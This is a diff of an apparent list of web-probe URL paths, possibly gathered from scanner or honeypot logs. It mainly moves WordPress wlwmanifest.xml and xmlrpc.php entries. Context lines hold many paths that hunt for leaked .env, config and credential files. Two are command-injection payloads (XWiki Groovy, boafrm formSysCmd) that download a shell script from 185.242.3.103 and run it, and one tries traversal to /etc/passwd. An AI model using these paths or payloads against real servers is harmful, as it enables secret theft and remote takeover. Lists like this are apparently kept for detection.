@@ -5188,6 +5188,7 @@ blog/wp-config.php
 blog/wp-content/plugins/cloudflare/.env
 blog/wp-content/themes/%2egit/config
 blog/wp-content/themes/.env
+blog/wp-includes/wlwmanifest.xml
 blog/wp/readme.html
 blog/www/.env
 blog1/.env
@@ -5400,6 +5401,7 @@ cms/.env/
 cms/application/configs/application.ini
 cms/config.env
 cms/routes/configs/routes.ini
+cms/wp-includes/wlwmanifest.xml
 cmsmessages/information%2easpx
 cmsmessages/information%2easpx%2ecs
 code/api/%2eenv
@@ -7357,6 +7359,7 @@ newinfo%2ephp
 newprod/.env
 news-app/%2eenv
 news-app/.env
+news/wp-includes/wlwmanifest.xml
 newsop/.env
 nexmo.env
 next/%2eenv
@@ -8381,6 +8384,7 @@ site/.env.local
 site/.env.save
 site/auth.json
 site/sendgrid.env
+site/wp-includes/wlwmanifest.xml
 site_cg/application/configs/application.ini
 site_cg/routes/configs/routes.ini
 siteinfo%2ephp
@@ -8395,6 +8399,7 @@ sites/default/settings.local.php
 sitestatic/%2eenv
 sitestatic/.env
 sitio/.env
+sito/wp-includes/wlwmanifest.xml
 skck_sidoarjo_code/.env
 skin/.env
 skinning-api/.env
@@ -8821,6 +8826,7 @@ test/med-decision/.env
 test/phpinfo%2ephp
 test/phpinfo.php
 test/wp-content/plugins/cloudflare/.env
+test/wp-includes/wlwmanifest.xml
 test0%2ephp
 test1
 test1%2ephp
@@ -9324,6 +9330,7 @@ web/env%2ejs
 web/phpinfo.php
 web/sendgrid.env
 web/settings/settings.py
+web/wp-includes/wlwmanifest.xml
 webapi/auth.cgi?api=SYNO.API.Info&version=1&method=query
 webapi/entry.cgi?api=SYNO.API.Info&version=1&method=query
 webapi/query.cgi?api=SYNO.API.Info&version=1&method=query&query=SYNO.BEE.AdminCenter.Auth
@@ -9362,6 +9369,7 @@ website/.env.local
 website/.env.production
 website/.env.staging
 website/config.env
+website/wp-includes/wlwmanifest.xml
 websocket/%2eenv
 websocket/.env
 webstatic/%2eenv
@@ -9396,6 +9404,7 @@ wordpress/wp-config%2ephp
 wordpress/wp-config-sample%2ephp
 wordpress/wp-config.php
 wordpress/wp-content/plugins/cloudflare/.env
+wordpress/wp-includes/wlwmanifest.xml
 wordpress/wp-json/batch/v1
 work/.env
 workers/.env
@@ -9509,6 +9518,7 @@ wp-content/wp-plugins/wp-heyloyalty/.env
 wp-cron.php
 wp-includes/rss-functions.php
 wp-includes/sendgrid_keys%2ejson
+wp-includes/wlwmanifest.xml
 wp-json/pm/v2/projects/1/update
 wp-json/wc/store/products
 wp-links-opml.php
@@ -9519,6 +9529,9 @@ wp-setup.sh
 wp/%2eenv
 wp/readme.html
 wp/wp-content/plugins/cloudflare/.env
+wp/wp-includes/wlwmanifest.xml
+wp1/wp-includes/wlwmanifest.xml
+wp2/wp-includes/wlwmanifest.xml
 wp_mail_smtp%2eini
 wpad.dat
 wpp-config%2ephp~
@@ -9563,6 +9576,7 @@ xampp/phpinfo%2ephp
 xdebug%2ephp
 xdebug_info%2ephp
 xipada/.env
+xmlrpc.php?rsd
 xprober.php
 xwiki/bin/get/Main/SolrSearch?media=rss&text=%7D%7D%7B%7Basync%20async%3Dfalse%7D%7D%7B%7Bgroovy%7D%7D%5B%22%2Fbin%2Fsh%22%2C%22-c%22%2C%22wget%20-qO%20%2Ftmp%2Fl%20http%3A%2F%2F185.242.3.103%2F%3Bsh%20%2Ftmp%2Fl%22%5D.execute%28%29%7B%7B%2Fgroovy%7D%7D%7B%7B%2Fasync%7D%7D
 xx-final/vue-heroes/%2eenv
@@ -11292,7 +11306,6 @@ blog/%2eenv?v=pp3zc
 blog/?w3tc_minify=6cc23.css
 blog/wp-content/plugins/dzs-videogallery/class_parts/.env
 blog/wp-content/plugins/mm-plugin/inc/vendors/.env
-blog/wp-includes/wlwmanifest.xml
 boafrm/formSysCmd?sysCmd=wget%20-qO%20%2Ftmp%2Fl%20http%3A%2F%2F185.242.3.103%2F%3Bsh%20%2Ftmp%2Fl
 bootstrap.properties?v=18e6211cdd6f10be
 bootstrap.yml?v=18e6211cd7b9c98c
@@ -11377,7 +11390,6 @@ cloud/.env.yaml
 cloud/Scraper.js?v=18e6211cb068a428
 cloudflare/.env.wrangler
 cloudformation.json
-cms/wp-includes/wlwmanifest.xml
 cmtq77l9idy06m
 codefresh.yml
 codeigniter.zip
@@ -12327,7 +12339,6 @@ new/.env.local?v=18e621125b6c3884
 new/.env.production?v=18e62112462c6c6f
 new/.env.staging?v=18e6211242217ab9
 new/.env?v=18e62112552c9c3d
-news/wp-includes/wlwmanifest.xml
 newsletter/.env
 next
 next.config.js?v=18e6211ff79ba162
@@ -12840,14 +12851,12 @@ site/configuration/.env
 site/data/.env
 site/env
 site/secrets/.env
-site/wp-includes/wlwmanifest.xml
 site_2025.zip
 site_2026.zip
 sites/%252eenv
 sites/%2eenv?v=PtoZJ
 sites/default/%2eenv?v=FfIl1
 sites/default/config.php
-sito/wp-includes/wlwmanifest.xml
 sms.py?v=18e62111c50cfaba
 smtp-relay-provider/credentials.env
 smtp/azure/sendmail.env
@@ -13052,7 +13061,6 @@ test/config/.env
 test/integration/.env
 test/wp-content/plugins/dzs-videogallery/class_parts/.env
 test/wp-content/plugins/mm-plugin/inc/vendors/.env
-test/wp-includes/wlwmanifest.xml
 testsuite/.env
 themes/default/.env
 themes/default/css.php
@@ -13222,7 +13230,6 @@ web/.env?v=18e6211187153d92
 web/api/config.js
 web/config.js
 web/html/.env
-web/wp-includes/wlwmanifest.xml
 web_2024.zip
 webclient/
 webpack-stats.json
@@ -13230,7 +13237,6 @@ webpack.config.js?v=18e6211f8eca67f6
 webserver/.env
 website/.env.sample
 website/.env?v=18e62111a9652313
-website/wp-includes/wlwmanifest.xml
 webvpn/
 wfs?service=WFS&request=GetCapabilities
 wg07c87q705po6
@@ -13244,7 +13250,6 @@ wordpress/%252eenv
 wordpress/%2eenv?v=yfu5k
 wordpress/wp-content/plugins/dzs-videogallery/class_parts/.env
 wordpress/wp-content/plugins/mm-plugin/inc/vendors/.env
-wordpress/wp-includes/wlwmanifest.xml
 worker%252ejs
 worker.js
 worker/%2eenv?v=9HID5
@@ -13316,15 +13321,11 @@ wp-content/wp-plugins/turtle-ad-network/base58php/.env
 wp-content/wp-plugins/user-export-with-their-meta-data/.env
 wp-content/wp-plugins/waves-ad-network/base58php/.env
 wp-includes/js/wp-emoji-release.min.js
-wp-includes/wlwmanifest.xml
 wp-json/bricks/v1/render_element
 wp-login.php?test=../../etc/passwd
 wp.tar.gz
 wp/wp-content/plugins/dzs-videogallery/class_parts/.env
 wp/wp-content/plugins/mm-plugin/inc/vendors/.env
-wp/wp-includes/wlwmanifest.xml
-wp1/wp-includes/wlwmanifest.xml
-wp2/wp-includes/wlwmanifest.xml
 wrua1grxfpg53v
 www%252etar%252egz
 www.git/reconx-42f5ca313c21
@@ -13347,7 +13348,6 @@ xampp/phpinfo.php?v=18e621123447ef2f
 xc4c9daqmjkoz3
 xfzp94bg5dy3tm
 xl4fvmn4ebdx5s
-xmlrpc.php?rsd
 xpvhykubaiexsm
 xsender/.env
 xw66z0iuafu2y0
